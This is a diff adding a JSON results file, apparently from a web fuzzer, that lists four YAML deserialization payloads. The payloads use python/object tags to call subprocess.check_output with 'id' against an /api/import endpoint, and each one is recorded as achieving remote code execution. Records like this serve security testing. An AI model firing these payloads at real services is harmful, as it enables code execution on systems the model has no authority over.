@@ -1,0 +1,58 @@
+[
+  {
+    "payload": "!!python/object/apply:subprocess.check_output [[\"id\"]]",
+    "endpoint": "/api/import",
+    "param": "data",
+    "vuln_type": "deser",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "yaml_deserialization"
+    ],
+    "parent_payload": "!!python/object/apply:subprocess.check_output [[\"id\"]]",
+    "generation": 0,
+    "discovery_time": 1775338751.301944
+  },
+  {
+    "payload": "POST:!!python/object/apply:subprocess.check_output [[\"id\"]]",
+    "endpoint": "/api/import",
+    "param": "body",
+    "vuln_type": "deser",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "yaml_post_deserialization"
+    ],
+    "parent_payload": "!!python/object/apply:subprocess.check_output [[\"id\"]]",
+    "generation": 0,
+    "discovery_time": 1775338751.324398
+  },
+  {
+    "payload": "!!python/object/new:subprocess.check_output\nargs: [[\"id\"]]",
+    "endpoint": "/api/import",
+    "param": "data",
+    "vuln_type": "deser",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "yaml_deserialization"
+    ],
+    "parent_payload": "!!python/object/new:subprocess.check_output\nargs: [[\"id\"]]",
+    "generation": 0,
+    "discovery_time": 1775338751.443315
+  },
+  {
+    "payload": "POST:!!python/object/new:subprocess.check_output\nargs: [[\"id\"]]",
+    "endpoint": "/api/import",
+    "param": "body",
+    "vuln_type": "deser",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "yaml_post_deserialization"
+    ],
+    "parent_payload": "!!python/object/new:subprocess.check_output\nargs: [[\"id\"]]",
+    "generation": 0,
+    "discovery_time": 1775338751.4603221
+  }
+]
